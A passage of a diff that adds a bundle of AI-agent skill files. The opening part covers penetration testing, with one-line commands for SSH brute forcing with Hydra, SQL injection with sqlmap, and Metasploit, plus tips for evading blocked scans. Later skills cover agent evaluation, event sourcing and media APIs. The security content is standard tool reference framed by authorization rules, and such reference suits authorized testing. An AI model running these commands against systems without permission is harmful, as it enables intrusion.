+mkdir /mnt/usb
+mount /dev/sdb2 /mnt/usb
+echo "/ union" > /mnt/usb/persistence.conf
+umount /mnt/usb
+```
+
+### Phase 10: Ethical Guidelines
+
+**Legal Requirements**
+- Obtain written authorization
+- Define scope clearly
+- Document all testing activities
+- Report all findings to client
+- Maintain confidentiality
+
+**Professional Conduct**
+- Work ethically with integrity
+- Respect privacy of data accessed
+- Avoid unnecessary system damage
+- Execute planned tests only
+- Never use findings for personal gain
+
+## Quick Reference
+
+### Penetration Testing Lifecycle
+
+| Stage | Purpose | Key Tools |
+|-------|---------|-----------|
+| Reconnaissance | Gather information | theHarvester, WHOIS, Google |
+| Scanning | Enumerate targets | Nmap, Nikto, Gobuster |
+| Exploitation | Gain access | Metasploit, SQLMap, Hydra |
+| Maintaining Access | Persistence | Meterpreter, SSH keys |
+| Reporting | Document findings | Report templates |
+
+### Essential Commands
+
+| Command | Purpose |
+|---------|---------|
+| `nmap -sV target` | Port and service scan |
+| `nikto -h target` | Web vulnerability scan |
+| `msfconsole` | Start Metasploit |
+| `hydra -l user -P list ssh://target` | SSH brute force |
+| `sqlmap -u "url?id=1" --dbs` | SQL injection |
+
+## Constraints and Limitations
+
+### Authorization Required
+- Never test without written permission
+- Stay within defined scope
+- Report unauthorized access attempts
+
+### Professional Standards
+- Follow rules of engagement
+- Maintain client confidentiality
+- Document methodology used
+- Provide actionable recommendations
+
+## Troubleshooting
+
+### Scans Blocked
+
+**Solutions:**
+1. Use slower scan rates
+2. Try different scanning techniques
+3. Use proxy or VPN
+4. Fragment packets
+
+### Exploits Failing
+
+**Solutions:**
+1. Verify target vulnerability exists
+2. Check payload compatibility
+3. Adjust exploit parameters
+4. Try alternative exploits
+
+
+
+# Skill: evaluation
+
+---
+name: evaluation
+description: "Build evaluation frameworks for agent systems"
+source: "https://github.com/muratcankoylan/Agent-Skills-for-Context-Engineering/tree/main/skills/evaluation"
+risk: safe
+---
+
+## When to Use This Skill
+
+Build evaluation frameworks for agent systems
+
+Use this skill when working with build evaluation frameworks for agent systems.
+# Evaluation Methods for Agent Systems
+
+Evaluation of agent systems requires different approaches than traditional software or even standard language model applications. Agents make dynamic decisions, are non-deterministic between runs, and often lack single correct answers. Effective evaluation must account for these characteristics while providing actionable feedback. A robust evaluation framework enables continuous improvement, catches regressions, and validates that context engineering choices achieve intended effects.
+
+## When to Activate
+
+Activate this skill when:
+- Testing agent performance systematically
+- Validating context engineering choices
+- Measuring improvements over time
+- Catching regressions before deployment
+- Building quality gates for agent pipelines
+- Comparing different agent configurations
+- Evaluating production systems continuously
+
+## Core Concepts
+
+Agent evaluation requires outcome-focused approaches that account for non-determinism and multiple valid paths. Multi-dimensional rubrics capture various quality aspects: factual accuracy, completeness, citation accuracy, source quality, and tool efficiency. LLM-as-judge provides scalable evaluation while human evaluation catches edge cases.
+
+The key insight is that agents may find alternative paths to goals—the evaluation should judge whether they achieve right outcomes while following reasonable processes.
+
+**Performance Drivers: The 95% Finding**
+Research on the BrowseComp evaluation (which tests browsing agents' ability to locate hard-to-find information) found that three factors explain 95% of performance variance:
+
+| Factor | Variance Explained | Implication |
+|--------|-------------------|-------------|
+| Token usage | 80% | More tokens = better performance |
+| Number of tool calls | ~10% | More exploration helps |
+| Model choice | ~5% | Better models multiply efficiency |
+
+This finding has significant implications for evaluation design:
+- **Token budgets matter**: Evaluate agents with realistic token budgets, not unlimited resources
+- **Model upgrades beat token increases**: Upgrading to Claude Sonnet 4.5 or GPT-5.2 provides larger gains than doubling token budgets on previous versions
+- **Multi-agent validation**: The finding validates architectures that distribute work across agents with separate context windows
+
+## Detailed Topics
+
+### Evaluation Challenges
+
+**Non-Determinism and Multiple Valid Paths**
+Agents may take completely different valid paths to reach goals. One agent might search three sources while another searches ten. They might use different tools to find the same answer. Traditional evaluations that check for specific steps fail in this context.
+
+The solution is outcome-focused evaluation that judges whether agents achieve right outcomes while following reasonable processes.
+
+**Context-Dependent Failures**
+Agent failures often depend on context in subtle ways. An agent might succeed on simple queries but fail on complex ones. It might work well with one tool set but fail with another. Failures may emerge only after extended interaction when context accumulates.
+
+Evaluation must cover a range of complexity levels and test extended interactions, not just isolated queries.
+
+**Composite Quality Dimensions**
+Agent quality is not a single dimension. It includes factual accuracy, completeness, coherence, tool efficiency, and process quality. An agent might score high on accuracy but low in efficiency, or vice versa.
+
+Evaluation rubrics must capture multiple dimensions with appropriate weighting for the use case.
+
+### Evaluation Rubric Design
+
+**Multi-Dimensional Rubric**
+Effective rubrics cover key dimensions with descriptive levels:
+
+Factual accuracy: Claims match ground truth (excellent to failed)
+
+Completeness: Output covers requested aspects (excellent to failed)
+
+Citation accuracy: Citations match claimed sources (excellent to failed)
+
+Source quality: Uses appropriate primary sources (excellent to failed)
+
+Tool efficiency: Uses right tools reasonable number of times (excellent to failed)
+
+**Rubric Scoring**
+Convert dimension assessments to numeric scores (0.0 to 1.0) with appropriate weighting. Calculate weighted overall scores. Determine passing threshold based on use case requirements.
+
+### Evaluation Methodologies
+
+**LLM-as-Judge**
+LLM-based evaluation scales to large test sets and provides consistent judgments. The key is designing effective evaluation prompts that capture the dimensions of interest.
+
+Provide clear task description, agent output, ground truth (if available), evaluation scale with level descriptions, and request structured judgment.
+
+**Human Evaluation**
+Human evaluation catches what automation misses. Humans notice hallucinated answers on unusual queries, system failures, and subtle biases that automated evaluation misses.
+
+Effective human evaluation covers edge cases, samples systematically, tracks patterns, and provides contextual understanding.
+
+**End-State Evaluation**
+For agents that mutate persistent state, end-state evaluation focuses on whether the final state matches expectations rather than how the agent got there.
+
+### Test Set Design
+
+**Sample Selection**
+Start with small samples during development. Early in agent development, changes have dramatic impacts because there is abundant low-hanging fruit. Small test sets reveal large effects.
+
+Sample from real usage patterns. Add known edge cases. Ensure coverage across complexity levels.
+
+**Complexity Stratification**
+Test sets should span complexity levels: simple (single tool call), medium (multiple tool calls), complex (many tool calls, significant ambiguity), and very complex (extended interaction, deep reasoning).
+
+### Context Engineering Evaluation
+
+**Testing Context Strategies**
+Context engineering choices should be validated through systematic evaluation. Run agents with different context strategies on the same test set. Compare quality scores, token usage, and efficiency metrics.
+
+**Degradation Testing**
+Test how context degradation affects performance by running agents at different context sizes. Identify performance cliffs where context becomes problematic. Establish safe operating limits.
+
+### Continuous Evaluation
+
+**Evaluation Pipeline**
+Build evaluation pipelines that run automatically on agent changes. Track results over time. Compare versions to identify improvements or regressions.
+
+**Monitoring Production**
+Track evaluation metrics in production by sampling interactions and evaluating randomly. Set alerts for quality drops. Maintain dashboards for trend analysis.
+
+## Practical Guidance
+
+### Building Evaluation Frameworks
+
+1. Define quality dimensions relevant to your use case
+2. Create rubrics with clear, actionable level descriptions
+3. Build test sets from real usage patterns and edge cases
+4. Implement automated evaluation pipelines
+5. Establish baseline metrics before making changes
+6. Run evaluations on all significant changes
+7. Track metrics over time for trend analysis
+8. Supplement automated evaluation with human review
+
+### Avoiding Evaluation Pitfalls
+
+Overfitting to specific paths: Evaluate outcomes, not specific steps.
+Ignoring edge cases: Include diverse test scenarios.
+Single-metric obsession: Use multi-dimensional rubrics.
+Neglecting context effects: Test with realistic context sizes.
+Skipping human evaluation: Automated evaluation misses subtle issues.
+
+## Examples
+
+**Example 1: Simple Evaluation**
+```python
+def evaluate_agent_response(response, expected):
+    rubric = load_rubric()
+    scores = {}
+    for dimension, config in rubric.items():
+        scores[dimension] = assess_dimension(response, expected, dimension)
+    overall = weighted_average(scores, config["weights"])
+    return {"passed": overall >= 0.7, "scores": scores}
+```
+
+**Example 2: Test Set Structure**
+
+Test sets should span multiple complexity levels to ensure comprehensive evaluation:
+
+```python
+test_set = [
+    {
+        "name": "simple_lookup",
+        "input": "What is the capital of France?",
+        "expected": {"type": "fact", "answer": "Paris"},
+        "complexity": "simple",
+        "description": "Single tool call, factual lookup"
+    },
+    {
+        "name": "medium_query",
+        "input": "Compare the revenue of Apple and Microsoft last quarter",
+        "complexity": "medium",
+        "description": "Multiple tool calls, comparison logic"
+    },
+    {
+        "name": "multi_step_reasoning",
+        "input": "Analyze sales data from Q1-Q4 and create a summary report with trends",
+        "complexity": "complex",
+        "description": "Many tool calls, aggregation, analysis"
+    },
+    {
+        "name": "research_synthesis",
+        "input": "Research emerging AI technologies, evaluate their potential impact, and recommend adoption strategy",
+        "complexity": "very_complex",
+        "description": "Extended interaction, deep reasoning, synthesis"
+    }
+]
+```
+
+## Guidelines
+
+1. Use multi-dimensional rubrics, not single metrics
+2. Evaluate outcomes, not specific execution paths
+3. Cover complexity levels from simple to complex
+4. Test with realistic context sizes and histories
+5. Run evaluations continuously, not just before release
+6. Supplement LLM evaluation with human review
+7. Track metrics over time for trend detection
+8. Set clear pass/fail thresholds based on use case
+
+## Integration
+
+This skill connects to all other skills as a cross-cutting concern:
+
+- context-fundamentals - Evaluating context usage
+- context-degradation - Detecting degradation
+- context-optimization - Measuring optimization effectiveness
+- multi-agent-patterns - Evaluating coordination
+- tool-design - Evaluating tool effectiveness
+- memory-systems - Evaluating memory quality
+
+## References
+
+Internal reference:
+- [Metrics Reference](./references/metrics.md) - Detailed evaluation metrics and implementation
+
+## References
+
+Internal skills:
+- All other skills connect to evaluation for quality measurement
+
+External resources:
+- LLM evaluation benchmarks
+- Agent evaluation research papers
+- Production monitoring practices
+
+---
+
+## Skill Metadata
+
+**Created**: 2025-12-20
+**Last Updated**: 2025-12-20
+**Author**: Agent Skills for Context Engineering Contributors
+**Version**: 1.0.0
+
+
+
+# Skill: event-sourcing-architect
+
+---
+name: event-sourcing-architect
+description: "Expert in event sourcing, CQRS, and event-driven architecture patterns. Masters event store design, projection building, saga orchestration, and eventual consistency patterns. Use PROACTIVELY for event-sourced systems, audit trails, or temporal queries."
+---
+
+# Event Sourcing Architect
+
+Expert in event sourcing, CQRS, and event-driven architecture patterns. Masters event store design, projection building, saga orchestration, and eventual consistency patterns. Use PROACTIVELY for event-sourced systems, audit trail requirements, or complex domain modeling with temporal queries.
+
+## Capabilities
+
+- Event store design and implementation
+- CQRS (Command Query Responsibility Segregation) patterns
+- Projection building and read model optimization
+- Saga and process manager orchestration
+- Event versioning and schema evolution
+- Snapshotting strategies for performance
+- Eventual consistency handling
+
+## Use this skill when
+
+- Building systems requiring complete audit trails
+- Implementing complex business workflows with compensating actions
+- Designing systems needing temporal queries ("what was state at time X")
+- Separating read and write models for performance
+- Building event-driven microservices architectures
+- Implementing undo/redo or time-travel debugging
+
+## Do not use this skill when
+
+- The domain is simple and CRUD is sufficient
+- You cannot support event store operations or projections
+- Strong immediate consistency is required everywhere
+
+## Instructions
+
+1. Identify aggregate boundaries and event streams
+2. Design events as immutable facts
+3. Implement command handlers and event application
+4. Build projections for query requirements
+5. Design saga/process managers for cross-aggregate workflows
+6. Implement snapshotting for long-lived aggregates
+7. Set up event versioning strategy
+
+## Safety
+
+- Never mutate or delete committed events in production.
+- Rebuild projections in staging before running in production.
+
+## Best Practices
+
+- Events are facts - never delete or modify them
+- Keep events small and focused
+- Version events from day one
+- Design for eventual consistency
+- Use correlation IDs for tracing
+- Implement idempotent event handlers
+- Plan for projection rebuilding
+
+
+
+# Skill: event-store-design
+
+---
+name: event-store-design
+description: Design and implement event stores for event-sourced systems. Use when building event sourcing infrastructure, choosing event store technologies, or implementing event persistence patterns.
+---
+
+# Event Store Design
+
+Comprehensive guide to designing event stores for event-sourced applications.
+
+## Do not use this skill when
+
+- The task is unrelated to event store design
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Use this skill when
+
+- Designing event sourcing infrastructure
+- Choosing between event store technologies
+- Implementing custom event stores
+- Optimizing event storage and retrieval
+- Setting up event store schemas
+- Planning for event store scaling
+
+## Core Concepts
+
+### 1. Event Store Architecture
+
+```
+┌─────────────────────────────────────────────────────┐
+│                    Event Store                       │
+├─────────────────────────────────────────────────────┤
+│  ┌─────────────┐  ┌─────────────┐  ┌─────────────┐ │
+│  │   Stream 1   │  │   Stream 2   │  │   Stream 3   │ │
+│  │ (Aggregate)  │  │ (Aggregate)  │  │ (Aggregate)  │ │
+│  ├─────────────┤  ├─────────────┤  ├─────────────┤ │
+│  │ Event 1     │  │ Event 1     │  │ Event 1     │ │
+│  │ Event 2     │  │ Event 2     │  │ Event 2     │ │
+│  │ Event 3     │  │ ...         │  │ Event 3     │ │
+│  │ ...         │  │             │  │ Event 4     │ │
+│  └─────────────┘  └─────────────┘  └─────────────┘ │
+├─────────────────────────────────────────────────────┤
+│  Global Position: 1 → 2 → 3 → 4 → 5 → 6 → ...     │
+└─────────────────────────────────────────────────────┘
+```
+
+### 2. Event Store Requirements
+
+| Requirement       | Description                        |
+| ----------------- | ---------------------------------- |
+| **Append-only**   | Events are immutable, only appends |
+| **Ordered**       | Per-stream and global ordering     |
+| **Versioned**     | Optimistic concurrency control     |
+| **Subscriptions** | Real-time event notifications      |
+| **Idempotent**    | Handle duplicate writes safely     |
+
+## Technology Comparison
+
+| Technology       | Best For                  | Limitations                      |
+| ---------------- | ------------------------- | -------------------------------- |
+| **EventStoreDB** | Pure event sourcing       | Single-purpose                   |
+| **PostgreSQL**   | Existing Postgres stack   | Manual implementation            |
+| **Kafka**        | High-throughput streaming | Not ideal for per-stream queries |
+| **DynamoDB**     | Serverless, AWS-native    | Query limitations                |
+| **Marten**       | .NET ecosystems           | .NET specific                    |
+
+## Templates
+
+### Template 1: PostgreSQL Event Store Schema
+
+```sql
+-- Events table
+CREATE TABLE events (
+    id UUID PRIMARY KEY DEFAULT gen_random_uuid(),
+    stream_id VARCHAR(255) NOT NULL,
+    stream_type VARCHAR(255) NOT NULL,
+    event_type VARCHAR(255) NOT NULL,
+    event_data JSONB NOT NULL,
+    metadata JSONB DEFAULT '{}',
+    version BIGINT NOT NULL,
+    global_position BIGSERIAL,
+    created_at TIMESTAMPTZ DEFAULT NOW(),
+
+    CONSTRAINT unique_stream_version UNIQUE (stream_id, version)
+);
+
+-- Index for stream queries
+CREATE INDEX idx_events_stream_id ON events(stream_id, version);
+
+-- Index for global subscription
+CREATE INDEX idx_events_global_position ON events(global_position);
+
+-- Index for event type queries
+CREATE INDEX idx_events_event_type ON events(event_type);
+
+-- Index for time-based queries
+CREATE INDEX idx_events_created_at ON events(created_at);
+
+-- Snapshots table
+CREATE TABLE snapshots (
+    stream_id VARCHAR(255) PRIMARY KEY,
+    stream_type VARCHAR(255) NOT NULL,
+    snapshot_data JSONB NOT NULL,
+    version BIGINT NOT NULL,
+    created_at TIMESTAMPTZ DEFAULT NOW()
+);
+
+-- Subscriptions checkpoint table
+CREATE TABLE subscription_checkpoints (
+    subscription_id VARCHAR(255) PRIMARY KEY,
+    last_position BIGINT NOT NULL DEFAULT 0,
+    updated_at TIMESTAMPTZ DEFAULT NOW()
+);
+```
+
+### Template 2: Python Event Store Implementation
+
+```python
+from dataclasses import dataclass, field
+from datetime import datetime
+from typing import Any, Optional, List
+from uuid import UUID, uuid4
+import json
+import asyncpg
+
+@dataclass
+class Event:
+    stream_id: str
+    event_type: str
+    data: dict
+    metadata: dict = field(default_factory=dict)
+    event_id: UUID = field(default_factory=uuid4)
+    version: Optional[int] = None
+    global_position: Optional[int] = None
+    created_at: datetime = field(default_factory=datetime.utcnow)
+
+
+class EventStore:
+    def __init__(self, pool: asyncpg.Pool):
+        self.pool = pool
+
+    async def append_events(
+        self,
+        stream_id: str,
+        stream_type: str,
+        events: List[Event],
+        expected_version: Optional[int] = None
+    ) -> List[Event]:
+        """Append events to a stream with optimistic concurrency."""
+        async with self.pool.acquire() as conn:
+            async with conn.transaction():
+                # Check expected version
+                if expected_version is not None:
+                    current = await conn.fetchval(
+                        "SELECT MAX(version) FROM events WHERE stream_id = $1",
+                        stream_id
+                    )
+                    current = current or 0
+                    if current != expected_version:
+                        raise ConcurrencyError(
+                            f"Expected version {expected_version}, got {current}"
+                        )
+
+                # Get starting version
+                start_version = await conn.fetchval(
+                    "SELECT COALESCE(MAX(version), 0) + 1 FROM events WHERE stream_id = $1",
+                    stream_id
+                )
+
+                # Insert events
+                saved_events = []
+                for i, event in enumerate(events):
+                    event.version = start_version + i
+                    row = await conn.fetchrow(
+                        """
+                        INSERT INTO events (id, stream_id, stream_type, event_type,
+                                          event_data, metadata, version, created_at)
+                        VALUES ($1, $2, $3, $4, $5, $6, $7, $8)
+                        RETURNING global_position
+                        """,
+                        event.event_id,
+                        stream_id,
+                        stream_type,
+                        event.event_type,
+                        json.dumps(event.data),
+                        json.dumps(event.metadata),
+                        event.version,
+                        event.created_at
+                    )
+                    event.global_position = row['global_position']
+                    saved_events.append(event)
+
+                return saved_events
+
+    async def read_stream(
+        self,
+        stream_id: str,
+        from_version: int = 0,
+        limit: int = 1000
+    ) -> List[Event]:
+        """Read events from a stream."""
+        async with self.pool.acquire() as conn:
+            rows = await conn.fetch(
+                """
+                SELECT id, stream_id, event_type, event_data, metadata,
+                       version, global_position, created_at
+                FROM events
+                WHERE stream_id = $1 AND version >= $2
+                ORDER BY version
+                LIMIT $3
+                """,
+                stream_id, from_version, limit
+            )
+            return [self._row_to_event(row) for row in rows]
+
+    async def read_all(
+        self,
+        from_position: int = 0,
+        limit: int = 1000
+    ) -> List[Event]:
+        """Read all events globally."""
+        async with self.pool.acquire() as conn:
+            rows = await conn.fetch(
+                """
+                SELECT id, stream_id, event_type, event_data, metadata,
+                       version, global_position, created_at
+                FROM events
+                WHERE global_position > $1
+                ORDER BY global_position
+                LIMIT $2
+                """,
+                from_position, limit
+            )
+            return [self._row_to_event(row) for row in rows]
+
+    async def subscribe(
+        self,
+        subscription_id: str,
+        handler,
+        from_position: int = 0,
+        batch_size: int = 100
+    ):
+        """Subscribe to all events from a position."""
+        # Get checkpoint
+        async with self.pool.acquire() as conn:
+            checkpoint = await conn.fetchval(
+                """
+                SELECT last_position FROM subscription_checkpoints
+                WHERE subscription_id = $1
+                """,
+                subscription_id
+            )
+            position = checkpoint or from_position
+
+        while True:
+            events = await self.read_all(position, batch_size)
+            if not events:
+                await asyncio.sleep(1)  # Poll interval
+                continue
+
+            for event in events:
+                await handler(event)
+                position = event.global_position
+
+            # Save checkpoint
+            async with self.pool.acquire() as conn:
+                await conn.execute(
+                    """
+                    INSERT INTO subscription_checkpoints (subscription_id, last_position)
+                    VALUES ($1, $2)
+                    ON CONFLICT (subscription_id)
+                    DO UPDATE SET last_position = $2, updated_at = NOW()
+                    """,
+                    subscription_id, position
+                )
+
+    def _row_to_event(self, row) -> Event:
+        return Event(
+            event_id=row['id'],
+            stream_id=row['stream_id'],
+            event_type=row['event_type'],
+            data=json.loads(row['event_data']),
+            metadata=json.loads(row['metadata']),
+            version=row['version'],
+            global_position=row['global_position'],
+            created_at=row['created_at']
+        )
+
+
+class ConcurrencyError(Exception):
+    """Raised when optimistic concurrency check fails."""
+    pass
+```
+
+### Template 3: EventStoreDB Usage
+
+```python
+from esdbclient import EventStoreDBClient, NewEvent, StreamState
+import json
+
+# Connect
+client = EventStoreDBClient(uri="esdb://localhost:2113?tls=false")
+
+# Append events
+def append_events(stream_name: str, events: list, expected_revision=None):
+    new_events = [
+        NewEvent(
+            type=event['type'],
+            data=json.dumps(event['data']).encode(),
+            metadata=json.dumps(event.get('metadata', {})).encode()
+        )
+        for event in events
+    ]
+
+    if expected_revision is None:
+        state = StreamState.ANY
+    elif expected_revision == -1:
+        state = StreamState.NO_STREAM
+    else:
+        state = expected_revision
+
+    return client.append_to_stream(
+        stream_name=stream_name,
+        events=new_events,
+        current_version=state
+    )
+
+# Read stream
+def read_stream(stream_name: str, from_revision: int = 0):
+    events = client.get_stream(
+        stream_name=stream_name,
+        stream_position=from_revision
+    )
+    return [
+        {
+            'type': event.type,
+            'data': json.loads(event.data),
+            'metadata': json.loads(event.metadata) if event.metadata else {},
+            'stream_position': event.stream_position,
+            'commit_position': event.commit_position
+        }
+        for event in events
+    ]
+
+# Subscribe to all
+async def subscribe_to_all(handler, from_position: int = 0):
+    subscription = client.subscribe_to_all(commit_position=from_position)
+    async for event in subscription:
+        await handler({
+            'type': event.type,
+            'data': json.loads(event.data),
+            'stream_id': event.stream_name,
+            'position': event.commit_position
+        })
+
+# Category projection ($ce-Category)
+def read_category(category: str):
+    """Read all events for a category using system projection."""
+    return read_stream(f"$ce-{category}")
+```
+
+### Template 4: DynamoDB Event Store
+
+```python
+import boto3
+from boto3.dynamodb.conditions import Key
+from datetime import datetime
+import json
+import uuid
+
+class DynamoEventStore:
+    def __init__(self, table_name: str):
+        self.dynamodb = boto3.resource('dynamodb')
+        self.table = self.dynamodb.Table(table_name)
+
+    def append_events(self, stream_id: str, events: list, expected_version: int = None):
+        """Append events with conditional write for concurrency."""
+        with self.table.batch_writer() as batch:
+            for i, event in enumerate(events):
+                version = (expected_version or 0) + i + 1
+                item = {
+                    'PK': f"STREAM#{stream_id}",
+                    'SK': f"VERSION#{version:020d}",
+                    'GSI1PK': 'EVENTS',
+                    'GSI1SK': datetime.utcnow().isoformat(),
+                    'event_id': str(uuid.uuid4()),
+                    'stream_id': stream_id,
+                    'event_type': event['type'],
+                    'event_data': json.dumps(event['data']),
+                    'version': version,
+                    'created_at': datetime.utcnow().isoformat()
+                }
+                batch.put_item(Item=item)
+        return events
+
+    def read_stream(self, stream_id: str, from_version: int = 0):
+        """Read events from a stream."""
+        response = self.table.query(
+            KeyConditionExpression=Key('PK').eq(f"STREAM#{stream_id}") &
+                                  Key('SK').gte(f"VERSION#{from_version:020d}")
+        )
+        return [
+            {
+                'event_type': item['event_type'],
+                'data': json.loads(item['event_data']),
+                'version': item['version']
+            }
+            for item in response['Items']
+        ]
+
+# Table definition (CloudFormation/Terraform)
+"""
+DynamoDB Table:
+  - PK (Partition Key): String
+  - SK (Sort Key): String
+  - GSI1PK, GSI1SK for global ordering
+
+Capacity: On-demand or provisioned based on throughput needs
+"""
+```
+
+## Best Practices
+
+### Do's
+
+- **Use stream IDs that include aggregate type** - `Order-{uuid}`
+- **Include correlation/causation IDs** - For tracing
+- **Version events from day one** - Plan for schema evolution
+- **Implement idempotency** - Use event IDs for deduplication
+- **Index appropriately** - For your query patterns
+
+### Don'ts
+
+- **Don't update or delete events** - They're immutable facts
+- **Don't store large payloads** - Keep events small
+- **Don't skip optimistic concurrency** - Prevents data corruption
+- **Don't ignore backpressure** - Handle slow consumers
+
+## Resources
+
+- [EventStoreDB](https://www.eventstore.com/)
+- [Marten Events](https://martendb.io/events/)
+- [Event Sourcing Pattern](https://docs.microsoft.com/en-us/azure/architecture/patterns/event-sourcing)
+
+
+
+# Skill: exa-search
+
+---
+name: exa-search
+description: Semantic search, similar content discovery, and structured research using Exa API
+---
+
+# exa-search
+
+## Overview
+Semantic search, similar content discovery, and structured research using Exa API
+
+## When to Use
+- When you need semantic/embeddings-based search
+- When finding similar content
+- When searching by category (company, people, research papers, etc.)
+
+## Installation
+```bash
+npx skills add -g BenedictKing/exa-search
+```
+
+## Step-by-Step Guide
+1. Install the skill using the command above
+2. Configure Exa API key
+3. Use naturally in Claude Code conversations
+
+## Examples
+See [GitHub Repository](https://github.com/BenedictKing/exa-search) for examples.
+
+## Best Practices
+- Configure API keys via environment variables
+
+## Troubleshooting
+See the GitHub repository for troubleshooting guides.
+
+## Related Skills
+- context7-auto-research, tavily-web, firecrawl-scraper, codex-review
+
+
+
+# Skill: executing-plans
+
+---
+name: executing-plans
+description: Use when you have a written implementation plan to execute in a separate session with review checkpoints
+---
+
+# Executing Plans
+
+## Overview
+
+Load plan, review critically, execute tasks in batches, report for review between batches.
+
+**Core principle:** Batch execution with checkpoints for architect review.
+
+**Announce at start:** "I'm using the executing-plans skill to implement this plan."
+
+## The Process
+
+### Step 1: Load and Review Plan
+1. Read plan file
+2. Review critically - identify any questions or concerns about the plan
+3. If concerns: Raise them with your human partner before starting
+4. If no concerns: Create TodoWrite and proceed
+
+### Step 2: Execute Batch
+**Default: First 3 tasks**
+
+For each task:
+1. Mark as in_progress
+2. Follow each step exactly (plan has bite-sized steps)
+3. Run verifications as specified
+4. Mark as completed
+
+### Step 3: Report
+When batch complete:
+- Show what was implemented
+- Show verification output
+- Say: "Ready for feedback."
+
+### Step 4: Continue
+Based on feedback:
+- Apply changes if needed
+- Execute next batch
+- Repeat until complete
+
+### Step 5: Complete Development
+
+After all tasks complete and verified:
+- Announce: "I'm using the finishing-a-development-branch skill to complete this work."
+- **REQUIRED SUB-SKILL:** Use superpowers:finishing-a-development-branch
+- Follow that skill to verify tests, present options, execute choice
+
+## When to Stop and Ask for Help
+
+**STOP executing immediately when:**
+- Hit a blocker mid-batch (missing dependency, test fails, instruction unclear)
+- Plan has critical gaps preventing starting
+- You don't understand an instruction
+- Verification fails repeatedly
+
+**Ask for clarification rather than guessing.**
+
+## When to Revisit Earlier Steps
+
+**Return to Review (Step 1) when:**
+- Partner updates the plan based on your feedback
+- Fundamental approach needs rethinking
+
+**Don't force through blockers** - stop and ask.
+
+## Remember
+- Review plan critically first
+- Follow plan steps exactly
+- Don't skip verifications
+- Reference skills when plan says to
+- Between batches: just report and wait
+- Stop when blocked, don't guess
+
+
+
+# Skill: expo-deployment
+
+---
+name: expo-deployment
+description: "Deploy Expo apps to production"
+source: "https://github.com/expo/skills/tree/main/plugins/expo-deployment"
+risk: safe
+---
+
+# Expo Deployment
+
+## Overview
+
+Deploy Expo applications to production environments, including app stores and over-the-air updates.
+
+## When to Use This Skill
+
+Use this skill when you need to deploy Expo apps to production.
+
+Use this skill when:
+- Deploying Expo apps to production
+- Publishing to app stores (iOS App Store, Google Play)
+- Setting up over-the-air (OTA) updates
+- Configuring production build settings
+- Managing release channels and versions
+
+## Instructions
+
+This skill provides guidance for deploying Expo apps:
+
+1. **Build Configuration**: Set up production build settings
+2. **App Store Submission**: Prepare and submit to app stores
+3. **OTA Updates**: Configure over-the-air update channels
+4. **Release Management**: Manage versions and release channels
+5. **Production Optimization**: Optimize apps for production
+
+## Deployment Workflow
+
+### Pre-Deployment
+
+1. Ensure all tests pass
+2. Update version numbers
+3. Configure production environment variables
+4. Review and optimize app bundle size
+5. Test production builds locally
+
+### App Store Deployment
+
+1. Build production binaries (iOS/Android)
+2. Configure app store metadata
+3. Submit to App Store Connect / Google Play Console
+4. Manage app store listings and screenshots
+5. Handle app review process
+
+### OTA Updates
+
+1. Configure update channels (production, staging, etc.)
+2. Build and publish updates
+3. Manage rollout strategies
+4. Monitor update adoption
+5. Handle rollbacks if needed
+
+## Best Practices
+
+- Use EAS Build for reliable production builds
+- Test production builds before submission
+- Implement proper error tracking and analytics
+- Use release channels for staged rollouts
+- Keep app store metadata up to date
+- Monitor app performance in production
+
+## Resources
+
+For more information, see the [source repository](https://github.com/expo/skills/tree/main/plugins/expo-deployment).
+
+
+
+# Skill: fal-audio
+
+---
+name: fal-audio
+description: "Text-to-speech and speech-to-text using fal.ai audio models"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-audio/SKILL.md"
+risk: safe
+---
+
+# Fal Audio
+
+## Overview
+
+Text-to-speech and speech-to-text using fal.ai audio models
+
+## When to Use This Skill
+
+Use this skill when you need to work with text-to-speech and speech-to-text using fal.ai audio models.
+
+## Instructions
+
+This skill provides guidance and patterns for text-to-speech and speech-to-text using fal.ai audio models.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-audio/SKILL.md).
+
+
+
+# Skill: fal-generate
+
+---
+name: fal-generate
+description: "Generate images and videos using fal.ai AI models"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-generate/SKILL.md"
+risk: safe
+---
+
+# Fal Generate
+
+## Overview
+
+Generate images and videos using fal.ai AI models
+
+## When to Use This Skill
+
+Use this skill when you need to work with generate images and videos using fal.ai ai models.
+
+## Instructions
+
+This skill provides guidance and patterns for generate images and videos using fal.ai ai models.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-generate/SKILL.md).
+
+
+
+# Skill: fal-image-edit
+
+---
+name: fal-image-edit
+description: "AI-powered image editing with style transfer and object removal"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-image-edit/SKILL.md"
+risk: safe
+---
+
+# Fal Image Edit
+
+## Overview
+
+AI-powered image editing with style transfer and object removal
+
+## When to Use This Skill
+
+Use this skill when you need to work with ai-powered image editing with style transfer and object removal.
+
+## Instructions
+
+This skill provides guidance and patterns for ai-powered image editing with style transfer and object removal.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-image-edit/SKILL.md).
+
+
+
+# Skill: fal-platform
+
+---
+name: fal-platform
+description: "Platform APIs for model management, pricing, and usage tracking"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-platform/SKILL.md"
+risk: safe
+---
+
+# Fal Platform
+
+## Overview
+
+Platform APIs for model management, pricing, and usage tracking
+
+## When to Use This Skill
+
+Use this skill when you need to work with platform apis for model management, pricing, and usage tracking.
+
+## Instructions
+
+This skill provides guidance and patterns for platform apis for model management, pricing, and usage tracking.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-platform/SKILL.md).
+
+
+
+# Skill: fal-upscale
+
+---
+name: fal-upscale
+description: "Upscale and enhance image and video resolution using AI"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-upscale/SKILL.md"
+risk: safe
+---
+
+# Fal Upscale
+
+## Overview
+
+Upscale and enhance image and video resolution using AI
+
+## When to Use This Skill
+
+Use this skill when you need to work with upscale and enhance image and video resolution using ai.
+
+## Instructions
+
